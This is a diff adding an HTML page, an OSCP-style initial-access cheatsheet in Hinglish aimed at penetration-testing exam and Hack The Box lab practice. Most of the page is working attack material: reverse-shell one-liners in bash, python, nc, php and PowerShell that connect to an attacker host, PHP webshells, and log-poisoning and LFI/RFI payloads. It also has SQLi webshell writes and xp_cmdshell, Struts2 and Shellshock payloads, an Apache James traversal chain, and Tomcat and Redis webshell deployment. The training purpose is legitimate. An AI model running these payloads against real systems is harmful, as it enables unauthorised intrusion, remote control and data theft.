@@ -1,0 +1,523 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>OSCP Initial Access — All-in-One Cheatsheet</title>
+<style>
+:root{
+ --bg:#0a0e14; --panel:#10141d; --border:#1e2430; --text:#e9ebef; --sub:#7c8698;
+ --accent:#3ddc84; --code-bg:#121725; --link:#5b9bf0; --warn:#f0a857;
+ color-scheme: dark;
+ box-sizing:border-box; padding-top:env(safe-area-inset-top,0px); padding-bottom:env(safe-area-inset-bottom,0px);
+}
+*{box-sizing:border-box}
+html{scroll-padding-top:env(safe-area-inset-top,0px)}
+body{margin:0;background:var(--bg);color:var(--text);font-family:-apple-system,Segoe UI,Roboto,sans-serif;line-height:1.5;display:flex;min-height:100%}
+aside{width:230px;flex:0 0 230px;background:var(--panel);border-right:1px solid var(--border);padding:16px 10px;position:sticky;top:0;height:100vh;overflow-y:auto}
+aside h1{font-size:14px;color:var(--accent);padding:0 8px;margin-bottom:12px;font-weight:700}
+aside a{display:block;color:var(--sub);text-decoration:none;font-size:13px;padding:7px 10px;border-radius:6px;margin-bottom:1px}
+aside a:hover{background:#ffffff0d;color:var(--text)}
+main{flex:1;padding:24px 28px;max-width:900px}
+section{margin-bottom:32px;padding-bottom:18px;border-bottom:1px solid var(--border)}
+h2{color:var(--text);font-size:19px;font-weight:700;margin:0 0 4px}
+h2 small{color:var(--sub);font-weight:normal;font-size:13px}
+h3{font-size:13px;color:var(--accent);margin:16px 0 6px;font-weight:600}
+p{color:#b4bac4;font-size:14px}
+pre{background:var(--code-bg);border:1px solid var(--border);border-radius:8px;padding:12px 14px;overflow-x:auto;font-size:13px;color:#e4e7ec}
+.cm{color:var(--sub);font-style:italic}
+code{font-family:ui-monospace,Consolas,monospace;color:var(--warn)}
+.tag{display:inline-block;background:#3ddc8426;color:var(--accent);border-radius:4px;padding:1px 6px;font-size:11px;margin-right:4px}
+table{width:100%;border-collapse:collapse;font-size:13px;margin:8px 0;display:block;overflow-x:auto}
+td,th{border:1px solid var(--border);padding:5px 8px;text-align:left;white-space:nowrap}
+@media (max-width:700px){body{flex-direction:column}aside{width:100%;height:auto;position:relative}main{padding:16px}}
+</style>
+</head>
+<body>
+<aside>
+<h1>⚡ OSCP INITIAL ACCESS</h1>
+<a href="#recon">01 · Recon / Nmap</a>
+<a href="#ftp">02 · FTP (21)</a>
+<a href="#ssh">03 · SSH (22)</a>
+<a href="#smtp">04 · SMTP (25)</a>
+<a href="#dns">05 · DNS (53)</a>
+<a href="#smb">06 · SMB (139/445)</a>
+<a href="#http">07 · HTTP(S) (80/443)</a>
+<a href="#lfi">08 · LFI/RFI/Upload</a>
+<a href="#sqli">09 · SQLi quick</a>
+<a href="#db">10 · MySQL/MSSQL</a>
+<a href="#winrm">11 · WinRM (5985)</a>
+<a href="#shells">12 · Reverse Shell Cheat</a>
+<a href="#privesc">13 · PrivEsc quick</a>
+<a href="#tools">14 · Tool checklist</a>
+<a href="#rce-arsenal">15 · RCE Arsenal (service-wise)</a>
+<a href="#resources">16 · Practical Resources</a>
+</aside>
+<main>
+
+<section id="recon">
+<h2>01 · Recon — Nmap <small>pehla kadam, hamesha</small></h2>
+<pre>nmap -p- --min-rate 5000 -T4 -vv -oN all-ports.txt $IP
+nmap -sCV -p&lt;ports&gt; -vv -oN nmap-full.txt $IP
+nmap -sU --top-ports 20 $IP   # UDP quick check</pre>
+<p><span class="tag">tip</span> <code>-p-</code> full TCP pehle, sirf open ports ko <code>-sCV</code> se deep scan karo — fast aur accurate dono.</p>
+</section>
+
+<section id="ftp">
+<h2>02 · FTP (21) — 10 famous RCE/abuse techniques</h2>
+<p>📖 <a href="https://0xdf.gitlab.io/2019/07/27/htb-lacasadepapel.html" style="color:var(--link)">Walkthrough (0xdf) — vsftpd 2.3.4 backdoor + path traversal to SSH key, HTB LaCasaDePapel</a></p>
+<pre>ftp $IP   # try anonymous/anonymous
+nmap --script ftp-anon,ftp-vsftpd-backdoor,ftp-proftpd-backdoor -p21 $IP</pre>
+
+<p><b>1. vsftpd 2.3.4 backdoor</b> — smiley `:)` in USER triggers shell on port 6200:</p>
+<pre>msfconsole -q -x "use exploit/unix/ftp/vsftpd_234_backdoor; set RHOSTS $IP; run"</pre>
+
+<p><b>2. ProFTPD mod_copy (CVE-2015-3306)</b> — arbitrary file copy, no auth:</p>
+<pre>SITE CPFR /etc/passwd
+SITE CPTO /var/www/html/dump.txt
+# ya seedha cron likho: SITE CPTO /etc/cron.d/pwn</pre>
+
+<p><b>3. ProFTPD 1.3.3c trojaned source backdoor</b> — hardcoded command trigger:</p>
+<pre>searchsploit proftpd 1.3.3c
+python2 proftpd_133c_backdoor.py $IP 21</pre>
+
+<p><b>4. ProFTPD mod_copy + LFI chain</b> — config file ko webroot mein copy karke secrets leak:</p>
+<pre>SITE CPFR /etc/proftpd/proftpd.conf
+SITE CPTO /var/www/html/conf.txt</pre>
+
+<p><b>5. Anonymous + web-root overlap</b> — FTP home hi web root ho to direct webshell:</p>
+<pre>ftp $IP
+put shell.php
+curl http://$IP/shell.php?c=id</pre>
+
+<p><b>6. Weak/default creds → SSH key injection</b> — FTP home == user $HOME:</p>
+<pre>ftp $IP
+cd .ssh
+put id_rsa.pub authorized_keys
+ssh -i id_rsa user@$IP</pre>
+
+<p><b>7. WS_FTP Server Ad Hoc Transfer deserialization (CVE-2023-40044)</b>:</p>
+<pre>searchsploit ws_ftp
+# unauth .NET deserialization via /AHT/ endpoint -> RCE</pre>
+
+<p><b>8. SolarWinds Serv-U memory corruption (CVE-2021-35211)</b>:</p>
+<pre>searchsploit serv-u
+msfconsole -q -x "use exploit/windows/ftp/solarwinds_serv-u_ssh; set RHOSTS $IP; run"</pre>
+
+<p><b>9. FileZilla Server admin interface default creds</b> — add user, upload, execute via web overlap or schtasks.</p>
+
+<p><b>10. Credential bruteforce → cron/webroot write</b>:</p>
+<pre>hydra -L users.txt -P rockyou.txt ftp://$IP
+# success ho to upload path check karo /var/www, /etc/cron.d writable hai ya nahi</pre>
+</section>
+
+<section id="ssh">
+<h2>03 · SSH — port 22</h2>
+<pre>ssh user@$IP -p 22
+hydra -l user -P rockyou.txt ssh://$IP   # weak creds hi max cases mein kaam karta hai
+ssh-audit $IP                             # version/weak algo check</pre>
+<p>Direct exploit rare hai — default/weak creds, leaked private keys (<code>id_rsa</code> from other service), ya LFI se key chori ye real path hote hain.</p>
+</section>
+
+<section id="smtp">
+<h2>04 · SMTP (25) — 10 famous RCE/abuse techniques (beginner steps)</h2>
+<p>📖 <a href="https://www.jaiminton.com/HTB/Solidstate/" style="color:var(--link)">Walkthrough (Jai Minton) — Apache James 2.3.2 RCE end-to-end, HTB Solidstate</a></p>
+<pre>nc -nv $IP 25
+VRFY root            # user enum
+smtp-user-enum -M VRFY -U users.txt -t $IP</pre>
+
+<h3>1. Apache James 2.3.2 admin console (CVE-2015-7611)</h3>
+<p>Step 1 — admin console dhoondo (default port 4555) aur default creds try karo:</p>
+<pre>nmap -p- --min-rate 5000 $IP        # admin port confirm karo (custom-mapped ho sakta hai)
+telnet $IP 4555
+# Login id: root  |  Password: root</pre>
+<p>Step 2 — ek "user" banao jiska naam ek path-traversal string ho (yeh directory create karega system path pe):</p>
+<pre>adduser ../../../../../../etc/bash_completion.d exploit</pre>
+<p>Step 3 — SMTP (port 25) pe jao, us "user" ko ek mail bhejo jiske body mein tumhara payload ho:</p>
+<pre>telnet $IP 25
+EHLO test
+MAIL FROM: &lt;a@a.com&gt;
+RCPT TO: &lt;../../../../../../etc/bash_completion.d@localhost&gt;
+DATA
+echo "bash -i >&amp; /dev/tcp/$LHOST/4444 0>&amp;1" | bash
+.
+QUIT</pre>
+<p>Step 4 — listener on karo aur naya bash session trigger hone ka wait karo (jaise koi SSH login kare target pe — yeh file global bash startup pe source hoti hai):</p>
+<pre>nc -lvnp 4444</pre>
+<p>Ready-made: <code>searchsploit -m linux/remote/35513.py</code> — yeh sab steps automate karta hai.</p>
+
+<h3>2. Exim 4.87–4.91 "Return of the WIZard" (CVE-2019-10149)</h3>
+<p>Step 1 — version confirm karo banner se (<code>nc -nv $IP 25</code>), agar 4.87–4.91 range mein ho to vulnerable.</p>
+<p>Step 2 — PoC download karo:</p>
+<pre>searchsploit exim 4.87
+searchsploit -m linux/remote/46974.sh</pre>
+<p>Step 3 — script ke andar apna LHOST/LPORT set karo, run karo — yeh ek crafted <code>RCPT TO</code> field bhejta hai jisme command-injection chars hote hain, jo delivery-queue retry ke process mein evaluate ho jaate hain:</p>
+<pre>bash 46974.sh $IP 25 'id'   # pehle harmless command se test karo</pre>
+<p>Step 4 — confirm hone pe reverse shell command daal do aur listener on karo.</p>
+
+<h3>3. PHPMailer header injection (CVE-2016-10033)</h3>
+<p>Website ka contact-form/mail-feature PHPMailer &lt;5.2.18 use kar raha ho to:</p>
+<p>Step 1 — form ke "From"/"Sender" field mein backtick-escaped flag inject karo jo sendmail ko extra CLI option de de:</p>
+<pre>From: "attacker\" -OQueueDirectory=/tmp -X/var/www/html/shell.php test@test.com"</pre>
+<p>Step 2 — mail body mein PHP webshell code daalo (<code>&lt;?php system($_GET['c']); ?&gt;</code>) — yeh <code>-X</code> flag ki wajah se file mein likha jaayega.</p>
+<p>Step 3 — form submit karo (Burp se raw POST request edit karna easier hai), fir:</p>
+<pre>curl "http://$IP/shell.php?c=id"</pre>
+
+<h3>4. Procmail `.forward` / `.procmailrc` pipe RCE</h3>
+<p>Agar koi aur vuln se tumhe kisi user ke home directory mein write access mil gaya ho (FTP/NFS/LFI write):</p>
+<pre>echo '|/bin/nc -e /bin/sh $LHOST 4444' > ~/.forward
+chmod 644 ~/.forward</pre>
+<p>Fir us user ko koi bhi mail bhejo (SMTP se) — deliver hote hi `.forward` ka command pipe-execute hoga:</p>
+<pre>swaks --to victim@$IP --from attacker@evil.com --server $IP --body "hi"</pre>
+
+<h3>5. Postfix/Sendmail open relay → phishing/pivot</h3>
+<p>Step 1 — relay test karo (external domain ko mail bhejne ki koshish):</p>
+<pre>swaks --to external@gmail.com --from spoofed@victimcorp.com --server $IP</pre>
+<p>Step 2 — agar accept ho jaaye (open relay confirmed), isse internal users ko spoofed/phishing mail bhejo jisme malicious attachment/link ho — yeh direct RCE nahi, balki credential-harvesting ya client-side exploit ka entry point hai.</p>
+
+<h3>Baaki (version-specific, kam common — pehle searchsploit check karo)</h3>
+<pre>6. Exim CVE-2019-15846 (TLS SNI overflow) -> searchsploit exim 4.92
+7. Exim CVE-2016-1531 (local privesc, Perl lib hijack)
+8. Sendmail 8.x legacy smrsh bypass -> searchsploit sendmail
+9. Zimbra mboximport chain (CVE-2022-27925) -> searchsploit zimbra
+10. MailEnable / hMailServer legacy buffer overflows -> version-specific PoC</pre>
+</section>
+
+<section id="dns">
+<h2>05 · DNS — port 53</h2>
+<pre>dig axfr @$IP domain.com          # zone transfer try
+dnsrecon -d domain.com -t axfr
+gobuster dns -d domain.com -w subdomains.txt</pre>
+</section>
+
+<section id="smb">
+<h2>06 · SMB — ports 139/445</h2>
+<p>📖 <a href="https://0xdf.gitlab.io/2021/05/11/htb-blue.html" style="color:var(--link)">Walkthrough (0xdf) — MS17-010 EternalBlue, HTB Blue (Metasploit + Python both shown)</a></p>
+<pre>smbclient -L //$IP/ -N
+enum4linux -a $IP
+crackmapexec smb $IP -u '' -p '' --shares
+smbmap -H $IP
+nmap --script smb-vuln* -p139,445 $IP</pre>
+<h3>5 SMB → RCE paths</h3>
+<pre># 1. Writable share jo web-root ho
+smbclient //$IP/wwwroot -N
+put shell.php
+curl http://$IP/shell.php?c=id
+
+# 2. Credential reuse across services
+crackmapexec smb $IP -u user -p pass
+crackmapexec winrm $IP -u user -p pass
+
+# 3. Share mein stored script/config misuse
+smbclient //$IP/scripts -N; get login.vbs    # edit+reupload if writable
+
+# 4. Vulnerable SMB service (MS17-010 neeche hai)
+
+# 5. SMB relay (NTLM relay to another host)
+responder -I eth0
+ntlmrelayx.py -tf targets.txt -smb2support</pre>
+<h3>EternalBlue (MS17-010)</h3>
+<pre>searchsploit ms17-010
+msfconsole -q -x "use exploit/windows/smb/ms17_010_eternalblue; set RHOSTS $IP; run"</pre>
+</section>
+
+<section id="http">
+<h2>07 · HTTP(S) — 80/443</h2>
+<pre>whatweb $IP
+gobuster dir -u http://$IP -w /usr/share/wordlists/dirb/common.txt -x php,txt,html
+nikto -h http://$IP
+wpscan --url http://$IP --enumerate vp,vt,u    # agar WordPress</pre>
+<p>Hamesha check karo: <code>robots.txt</code>, <code>/.git/</code>, comments in page source, version banners.</p>
+</section>
+
+<section id="lfi">
+<h2>08 · LFI / RFI / File Upload — full RCE pathways</h2>
+<p>📖 <a href="https://0xdf.gitlab.io/2018/09/08/htb-poison.html" style="color:var(--link)">Walkthrough (0xdf) — LFI + Apache log poisoning to webshell, HTB Poison</a></p>
+
+<h3>LFI → RCE (7 pathways)</h3>
+<p><b>1. Log Poisoning</b> (Apache/Nginx access log):</p>
+<pre>curl -A "&lt;?php system($_GET['c']); ?&gt;" http://$IP/
+curl "http://$IP/index.php?page=../../../var/log/apache2/access.log&amp;c=id"</pre>
+<p><b>2. PHP Session Poisoning</b>:</p>
+<pre>curl "http://$IP/index.php?lang=&lt;?php system('id');?&gt;"   # value PHPSESSID file me likha jaata hai
+curl "http://$IP/index.php?page=../../../../var/lib/php/sessions/sess_&lt;PHPSESSID&gt;"</pre>
+<p><b>3. /proc/self/environ</b> (User-Agent injection):</p>
+<pre>curl -A "&lt;?php system('id'); ?&gt;" "http://$IP/index.php?page=../../../../proc/self/environ"</pre>
+<p><b>4. Uploaded File Inclusion</b> — image mein PHP embed, fir LFI se include:</p>
+<pre>echo 'GIF89a; &lt;?php system($_GET["c"]); ?&gt;' > shell.gif   # upload karo
+curl "http://$IP/index.php?page=../uploads/shell.gif&amp;c=id"</pre>
+<p><b>5. SSH Log Poisoning</b>:</p>
+<pre>ssh '&lt;?php system($_GET["c"]); ?&gt;'@$IP           # username field, fails hoga par log likha jayega
+curl "http://$IP/index.php?page=../../../../var/log/auth.log&amp;c=id"</pre>
+<p><b>6. PHP Wrapper Abuse</b>:</p>
+<pre>php://filter/convert.base64-encode/resource=config.php
+php://input           # POST body = php code, with include(php://input)
+data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+
+expect://id</pre>
+<p><b>7. Writable Configuration Files</b> — config file jo LFI ke through include hota ho aur writable ho (via another upload/write primitive), usme PHP code inject karo.</p>
+
+<h3>RFI → RCE</h3>
+<pre># allow_url_include=On zaroori hai
+echo '&lt;?php system($_GET["c"]); ?&gt;' > shell.txt
+python3 -m http.server 80
+curl "http://$IP/index.php?page=http://$LHOST/shell.txt&amp;c=id"</pre>
+
+<h3>File Upload → RCE (10 techniques)</h3>
+<pre>1. Extension bypass:      shell.phP / shell.pHp5 / shell.phtml
+2. MIME-type bypass:      Burp me Content-Type: image/png rakho, content php rakho
+3. Double extension:      shell.php.jpg
+4. Null byte (legacy):    shell.php%00.jpg
+5. Magic byte bypass:     GIF89a;&lt;?php system($_GET['c']);?&gt;
+6. Plain web shell:       <?php system($_GET['c']); ?> as shell.php
+7. SVG + processing:      &lt;image xlink:href="expr:... "/&gt; (ImageTragick CVE-2016-3714, Ghostscript RCE via SVG->PDF conversion)
+8. Archive extraction:    zip-slip — filename ../../../../var/www/html/shell.php inside zip, server auto-extracts path traversal
+9. .htaccess upload:      AddType application/x-httpd-php .jpg  (upload this first, then upload shell.jpg)
+10. Upload + LFI chain:   .txt/.jpg me PHP daalo (non-exec ext allowed), fir LFI se include karke execute karo</pre>
+
+<h3>File Upload / Download → SSH key read via path traversal</h3>
+<pre># agar download/view endpoint filename param leta hai bina sanitize kiye:
+curl "http://$IP/download.php?file=../../../../home/user/.ssh/id_rsa" -o id_rsa
+chmod 600 id_rsa
+ssh -i id_rsa user@$IP
+
+# zip-slip se likhna bhi possible: upload.zip ke andar filename
+# ../../../../home/user/.ssh/authorized_keys  -> apni public key wahan likh do -> passwordless SSH</pre>
+</section>
+
+<section id="sqli">
+<h2>09 · SQLi quick wins</h2>
+<p>📖 <a href="https://0xdf.gitlab.io/2019/11/09/htb-jarvis.html" style="color:var(--link)">Walkthrough (0xdf) — manual SQLi + sqlmap → webshell write, HTB Jarvis</a></p>
+<pre>' OR '1'='1
+admin'-- -
+sqlmap -u "http://$IP/item?id=1" --batch --dbs
+sqlmap -u "http://$IP/item?id=1" -D dbname --tables --dump
+sqlmap -u "http://$IP/item?id=1" --os-shell     # if stacked queries + FILE priv</pre>
+<h3>SQLi → RCE pathways (db-specific)</h3>
+<pre># MySQL - INTO OUTFILE webshell
+' UNION SELECT "&lt;?php system($_GET['c']);?&gt;",2,3 INTO OUTFILE '/var/www/html/shell.php'-- -
+
+# MSSQL - xp_cmdshell enable + exec
+'; EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;--
+'; EXEC xp_cmdshell 'whoami';--
+
+# PostgreSQL - COPY PROGRAM (superuser)
+'; COPY (SELECT '') TO PROGRAM 'id';--
+
+# sqlmap automated
+sqlmap -u "$URL" --os-shell
+sqlmap -u "$URL" --file-write=shell.php --file-dest=/var/www/html/shell.php</pre>
+</section>
+
+<section id="db">
+<h2>10 · MySQL (3306) / MSSQL (1433)</h2>
+<pre># MySQL
+mysql -h $IP -u root -p
+mysql -h $IP -u root -p -e "select load_file('/etc/passwd');"
+
+# MSSQL
+impacket-mssqlclient user:pass@$IP -windows-auth
+EXEC xp_cmdshell 'whoami';          -- if enabled</pre>
+</section>
+
+<section id="winrm">
+<h2>11 · WinRM — 5985/5986</h2>
+<p>📖 <a href="https://0xdf.gitlab.io/2024/04/13/htb-hospital.html" style="color:var(--link)">Walkthrough (0xdf) — upload filter bypass → webshell → Evil-WinRM, HTB Hospital</a></p>
+<pre>evil-winrm -i $IP -u user -p 'pass'
+crackmapexec winrm $IP -u user -p pass</pre>
+</section>
+
+<section id="shells">
+<h2>12 · Reverse Shell Cheat</h2>
+<pre># listener
+nc -lvnp 4444
+
+# bash
+bash -i >&amp; /dev/tcp/$LHOST/4444 0>&amp;1
+
+# python
+python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("LHOST",4444));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn("bash")'
+
+# nc classic
+nc -e /bin/sh $LHOST 4444
+
+# php
+php -r '$sock=fsockopen("LHOST",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+
+# windows powershell
+powershell -nop -c "$c=New-Object Net.Sockets.TCPClient('LHOST',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1 | Out-String );$r2=$r+'PS '+(pwd).Path+'> ';$sb=([text.encoding]::ASCII).GetBytes($r2);$s.Write($sb,0,$sb.Length);$s.Flush()}"
+
+# stabilize linux shell
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+# Ctrl+Z, then:
+stty raw -echo; fg; export TERM=xterm</pre>
+</section>
+
+<section id="privesc">
+<h2>13 · PrivEsc quick refs</h2>
+<pre># Linux
+find / -perm -4000 -type f 2>/dev/null       # SUID
+sudo -l
+./linpeas.sh
+
+# Windows
+whoami /priv
+systeminfo
+./winpeas.exe</pre>
+<p>SUID/sudo mila to turant <b>GTFOBins</b> check karo uss binary ke liye.</p>
+</section>
+
+<section id="tools" style="border-bottom:none">
+<h2>14 · Tool checklist</h2>
+<table>
+<tr><th>Category</th><th>Tools</th></tr>
+<tr><td>Recon</td><td>nmap, whatweb, nikto, gobuster, dnsrecon</td></tr>
+<tr><td>SMB/AD</td><td>enum4linux, smbclient, crackmapexec, impacket, BloodHound</td></tr>
+<tr><td>Web</td><td>burpsuite, sqlmap, wpscan, ffuf</td></tr>
+<tr><td>Bruteforce</td><td>hydra, medusa</td></tr>
+<tr><td>Exploit DB</td><td>searchsploit, metasploit</td></tr>
+<tr><td>PrivEsc</td><td>linpeas.sh, winpeas.exe, pspy, GTFOBins</td></tr>
+</table>
+</section>
+
+<section id="rce-arsenal" style="border-bottom:none">
+<h2>15 · RCE Arsenal — service-wise <small>jitna commonly milta hai OSCP/HTB mein</small></h2>
+
+<h3>FTP — ProFTPD mod_copy (CVE-2015-3306)</h3>
+<pre>SITE CPFR /etc/passwd
+SITE CPTO /var/www/html/passwd.txt    # arbitrary file copy -> LFI/RCE chain</pre>
+
+<h3>SMTP — Exim (CVE-2019-10149 "Return of the WIZard")</h3>
+<pre>searchsploit exim 4.87
+# RCE via crafted RCPT TO when local_delivery queue runs, unauth pre-4.92</pre>
+
+<h3>SMB — SambaCry (CVE-2017-7494)</h3>
+<pre>searchsploit samba 4.5
+msfconsole -q -x "use exploit/linux/samba/is_known_pipename; set RHOSTS $IP; run"
+# upload .so via writable share, trigger via pipe</pre>
+<pre># Creds mil gaye to direct shell:
+impacket-psexec user:pass@$IP
+impacket-wmiexec user:pass@$IP
+crackmapexec smb $IP -u user -p pass -x whoami</pre>
+
+<h3>RDP — BlueKeep (CVE-2019-0708)</h3>
+<pre>searchsploit bluekeep
+msfconsole -q -x "use exploit/windows/rdp/cve_2019_0708_bluekeep_rce; set RHOSTS $IP; run"
+xfreerdp /u:user /p:pass /v:$IP          # creds mil jaye to direct login</pre>
+
+<h3>HTTP — Apache Struts2 (CVE-2017-5638 / S2-045)</h3>
+<pre>curl -H "Content-Type: %{(#test='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#context.setMemberAccess(#dm)).(#cmd='id').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}" $URL</pre>
+
+<h3>HTTP — Shellshock (CVE-2014-6271)</h3>
+<pre>curl -A "() { :; }; echo; /bin/bash -c 'cat /etc/passwd'" http://$IP/cgi-bin/vuln.cgi
+nmap --script http-shellshock --script-args uri=/cgi-bin/vuln.cgi $IP</pre>
+
+<h3>CMS — Drupalgeddon2 (CVE-2018-7600)</h3>
+<pre>searchsploit drupal 7 2018
+python3 drupalgeddon2.py http://$IP 'id'</pre>
+
+<h3>Jenkins — Script Console RCE</h3>
+<pre># /script endpoint, agar auth bypass ya default creds mile:
+println "id".execute().text
+# ya Groovy reverse shell payload wahi console mein paste karo</pre>
+
+<h3>Tomcat Manager — PUT upload RCE</h3>
+<pre>msfvenom -p java/jsp_shell_reverse_tcp LHOST=$LHOST LPORT=4444 -f war -o shell.war
+curl --upload-file shell.war -u admin:admin "http://$IP:8080/manager/text/deploy?path=/shell"
+curl http://$IP:8080/shell/</pre>
+
+<h3>Redis — Unauth RCE via webshell write</h3>
+<pre>redis-cli -h $IP
+CONFIG SET dir /var/www/html
+CONFIG SET dbfilename shell.php
+SET x "<?php system($_GET['c']); ?>"
+SAVE</pre>
+
+<h3>PostgreSQL — COPY TO/FROM PROGRAM (9.3+)</h3>
+<pre>psql -h $IP -U postgres
+COPY (SELECT '') TO PROGRAM 'id';   -- needs superuser</pre>
+
+<h3>NFS — misconfigured no_root_squash</h3>
+<pre>showmount -e $IP
+mount -o rw,vers=3 $IP:/share /mnt
+cp /bin/bash /mnt/; chmod +s /mnt/bash   # on attacker, as root</pre>
+
+<h3>Oracle TNS (1521)</h3>
+<pre>odat.py all -s $IP
+sqlplus scott/tiger@$IP/XE</pre>
+
+<h3>WinRM / WMI with creds — full Windows foothold</h3>
+<pre>evil-winrm -i $IP -u user -p pass
+impacket-wmiexec user:pass@$IP</pre>
+
+<h3>Java deserialization (generic)</h3>
+<pre>ysoserial -p CommonsCollections5 'bash -c {echo,BASE64_PAYLOAD}|{base64,-d}|bash' > ser.bin
+# post ser.bin to vulnerable endpoint (JBoss, WebLogic, Jenkins remoting, etc.)</pre>
+
+<p><span class="tag">note</span> har CVE ka exact PoC version-specific hota hai — <code>searchsploit &lt;service&gt; &lt;version&gt;</code> hamesha pehle chalao, upar wale sirf pattern/skeleton hain.</p>
+</section>
+
+<section id="resources" style="border-bottom:none">
+<h2>16 · Practical Resources — yahan se detail steps padho</h2>
+<p style="color:var(--sub)">Har technique ka exact step-by-step walkthrough in links pe milega — inhe bookmark karo:</p>
+<table>
+<tr><th>Topic</th><th>Link</th></tr>
+<tr><td>FTP pentest methodology</td><td><a href="https://hacktricks.wiki/en/network-services-pentesting/pentesting-ftp/index.html" style="color:var(--link)">HackTricks — Pentesting FTP</a></td></tr>
+<tr><td>SMTP pentest + log poisoning</td><td><a href="https://hacktricks.wiki/en/network-services-pentesting/pentesting-smtp/index.html" style="color:var(--link)">HackTricks — Pentesting SMTP</a></td></tr>
+<tr><td>SMB pentest + relay</td><td><a href="https://hacktricks.wiki/en/network-services-pentesting/pentesting-smb/index.html" style="color:var(--link)">HackTricks — Pentesting SMB</a></td></tr>
+<tr><td>File Inclusion (LFI/RFI) full guide</td><td><a href="https://hacktricks.wiki/en/pentesting-web/file-inclusion/index.html" style="color:var(--link)">HackTricks — File Inclusion/Path Traversal</a></td></tr>
+<tr><td>File Upload bypass techniques</td><td><a href="https://hacktricks.wiki/en/pentesting-web/file-upload/index.html" style="color:var(--link)">HackTricks — File Upload</a></td></tr>
+<tr><td>SQL Injection (all DBs)</td><td><a href="https://github.com/HackTricks-wiki/hacktricks/blob/master/src/pentesting-web/sql-injection/README.md" style="color:var(--link)">HackTricks — SQL Injection</a></td></tr>
+<tr><td>SQLi payload library</td><td><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/SQL%20Injection" style="color:var(--link)">PayloadsAllTheThings — SQL Injection</a></td></tr>
+<tr><td>Command Injection payloads</td><td><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection" style="color:var(--link)">PayloadsAllTheThings — Command Injection</a></td></tr>
+<tr><td>Command Injection theory</td><td><a href="https://portswigger.net/web-security/os-command-injection" style="color:var(--link)">PortSwigger Web Academy — OS Command Injection</a></td></tr>
+<tr><td>Full payload library (XSS, SSTI, upload, all)</td><td><a href="https://github.com/swisskyrepo/PayloadsAllTheThings" style="color:var(--link)">PayloadsAllTheThings — main repo</a></td></tr>
+<tr><td>General OSCP-style cheatsheet</td><td><a href="https://github.com/BlessedRebuS/OSCP-Pentesting-Cheatsheet" style="color:var(--link)">OSCP-Pentesting-Cheatsheet (GitHub)</a></td></tr>
+<tr><td>Exploit PoCs / searchsploit source</td><td><a href="https://www.exploit-db.com" style="color:var(--link)">Exploit-DB</a></td></tr>
+<tr><td>SUID/sudo privesc abuse</td><td><a href="https://gtfobins.github.io" style="color:var(--link)">GTFOBins</a></td></tr>
+<tr><td>Windows LOLBins privesc</td><td><a href="https://lolbas-project.github.io" style="color:var(--link)">LOLBAS Project</a></td></tr>
+</table>
+
+<h3>More HackTricks methodology pages</h3>
+<table>
+<tr><th>Topic</th><th>Link</th></tr>
+<tr><td>DNS pentest (zone transfer etc)</td><td><a href="https://angelica.gitbook.io/hacktricks/network-services-pentesting/pentesting-dns" style="color:var(--link)">HackTricks — Pentesting DNS</a></td></tr>
+<tr><td>SSH pentest</td><td><a href="https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-ssh.html" style="color:var(--link)">HackTricks — Pentesting SSH/SFTP</a></td></tr>
+<tr><td>File Inclusion/Path Traversal full</td><td><a href="https://angelica.gitbook.io/hacktricks/pentesting-web/file-inclusion" style="color:var(--link)">HackTricks — File Inclusion</a></td></tr>
+<tr><td>Active Directory Methodology</td><td><a href="https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html" style="color:var(--link)">HackTricks — AD Methodology</a></td></tr>
+<tr><td>MSSQL injection payloads</td><td><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/MSSQL%20Injection.md" style="color:var(--link)">PayloadsAllTheThings — MSSQL Injection</a></td></tr>
+</table>
+
+<h3>HTB box walkthroughs (practical, step-by-step)</h3>
+<table>
+<tr><th>Box</th><th>What it teaches</th><th>Link</th></tr>
+<tr><td>Lame</td><td>vsftpd 2.3.4 classic backdoor</td><td><a href="https://medium.com/@thecyberoutpost/htb-lame-walkthrough-256fd5c6dabc" style="color:var(--link)">writeup</a></td></tr>
+<tr><td>Pikaboo</td><td>LFI + FTP log poisoning</td><td><a href="https://0xdf.gitlab.io/2021/12/04/htb-pikaboo.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Trick</td><td>LFI mail poisoning + SSH key read</td><td><a href="https://0xdf.gitlab.io/2022/10/29/htb-trick.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Zipping</td><td>SQLi filter-bypass → webshell via LFI</td><td><a href="https://0xdf.gitlab.io/2024/01/13/htb-zipping.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Validation</td><td>Second-order SQLi → webshell</td><td><a href="https://0xdf.gitlab.io/2021/09/14/htb-validation.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Control</td><td>SQLi → webshell on IIS/Windows</td><td><a href="https://0xdf.gitlab.io/2020/04/25/htb-control.html" style="color:var(--link)">0xdf</a></td></tr>
